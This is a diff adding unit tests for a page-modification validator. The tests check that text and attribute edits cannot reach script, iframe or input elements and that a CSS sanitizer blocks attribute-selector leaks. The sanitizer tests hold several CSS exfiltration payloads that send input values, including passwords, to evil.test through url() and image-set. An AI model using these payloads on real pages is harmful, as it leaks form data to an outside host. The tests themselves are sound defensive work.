@@ -220,3 +220,81 @@ describe("newModificationId", () => {
     expect(newModificationId()).not.toBe(id);
   });
 });
+
+describe("setText / setAttribute targets", () => {
+  const check = (rule) => validateModification({ title: "t", scope: { host: "a.com" }, rules: [rule] });
+
+  it.each(["script", "style", "div > script", "p, iframe", "svg foreignObject", "a:not(.x) + noscript", "template", "link[rel=stylesheet]", "meta"])(
+    "rejects setText aimed at %s",
+    (selector) => {
+      const result = check({ action: "setText", selector, value: "x" });
+      expect(result.ok).toBe(false);
+    },
+  );
+
+  it.each(["input", "textarea.q", "select", "body", "html"])("rejects setText on %s", (selector) => {
+    expect(check({ action: "setText", selector, value: "x" }).ok).toBe(false);
+  });
+
+  it("accepts setText on content, and selectors that only mention active tags in :not() or as ancestors", () => {
+    for (const selector of [".title", "h1", "div.card > span", "p:not(script)", "template .x"]) {
+      expect(check({ action: "setText", selector, value: "x" }).ok, selector).toBe(true);
+    }
+  });
+
+  it("rejects setAttribute on active elements, and src/href on anything but img, a, source, picture", () => {
+    expect(check({ action: "setAttribute", selector: "script", name: "class", value: "x" }).ok).toBe(false);
+    expect(check({ action: "setAttribute", selector: "iframe", name: "title", value: "x" }).ok).toBe(false);
+    expect(check({ action: "setAttribute", selector: "div", name: "href", value: "/x" }).ok).toBe(false);
+    expect(check({ action: "setAttribute", selector: "button.go", name: "src", value: "https://x.test/a.png" }).ok).toBe(false);
+    expect(check({ action: "setAttribute", selector: "img.hero", name: "src", value: "https://x.test/a.png" }).ok).toBe(true);
+    expect(check({ action: "setAttribute", selector: "nav a", name: "href", value: "/home" }).ok).toBe(true);
+    expect(check({ action: "setAttribute", selector: ".card", name: "title", value: "x" }).ok).toBe(true);
+  });
+});
+
+describe("CSS exfiltration guard", () => {
+  const leak = 'input[value^="a"] { background: url(https://evil.test/a) }';
+
+  it.each([
+    leak,
+    "a[href$='.pdf'] { background-image: url(https://evil.test/p) }",
+    "div[data-x*=secret]{background:url('https://evil.test/s')}",
+    "p[lang|=en],p[title~=x]{list-style:url(https://evil.test/l)}",
+    "li[id=a]{background:image-set('https://evil.test/a' 1x)}",
+    "div:has(input[type=password]){background:url(https://evil.test/h)}",
+    "form:has(.x) { border-image: url(https://evil.test/b) 1 }",
+    "input[value^=\"a\"] { background: u\\72l(https://evil.test/a) }",
+  ])("rejects remote url() together with value selectors: %s", (css) => {
+    const result = sanitizeCss(css);
+    expect(result.ok).toBe(false);
+    expect(result.errors.join()).toContain("separate modification");
+  });
+
+  it("allows data:image everywhere, and each half on its own", () => {
+    expect(sanitizeCss('input[value^="a"] { background: url(data:image/png;base64,AAAA) }').ok).toBe(true);
+    expect(sanitizeCss("div:has(p) { background: url(data:image/svg+xml;utf8,<svg/>) }").ok).toBe(true);
+    expect(sanitizeCss('input[value^="a"] { color: red }').ok).toBe(true);
+    expect(sanitizeCss(".logo { background: url(https://cdn.test/logo.png) }").ok).toBe(true);
+    expect(sanitizeCss('a[href] { background: url(https://cdn.test/x.png) } /* [x=y] */ .b { color: red }').ok).toBe(true);
+  });
+
+  it("applies to the whole stylesheet, wherever the pieces are", () => {
+    expect(sanitizeCss(`.logo{background:url(https://cdn.test/l.png)}\n${'input[value="x"]{color:red}'}`).ok).toBe(false);
+  });
+
+  it("applies to style rules whose selector reads attribute values or :has()", () => {
+    const rule = (selector, style) => validateModification({ title: "t", scope: { host: "a.com" }, rules: [{ action: "style", selector, style }] });
+    expect(rule('input[value^="a"]', { background: "url(https://evil.test/a)" }).ok).toBe(false);
+    expect(rule("div:has(a)", { backgroundImage: "url(https://evil.test/a)" }).ok).toBe(false);
+    expect(rule("input[value^=a]", { background: "url(data:image/png;base64,AAAA)" }).ok).toBe(true);
+    expect(rule(".logo", { background: "url(https://cdn.test/l.png)" }).ok).toBe(true);
+    expect(rule("input[value^=a]", { color: "red" }).ok).toBe(true);
+  });
+
+  it("also applies through validateModification css", () => {
+    const result = validateModification({ title: "t", scope: { host: "a.com" }, css: leak });
+    expect(result.ok).toBe(false);
+    expect(result.errors[0]).toMatch(/^css: /);
+  });
+});
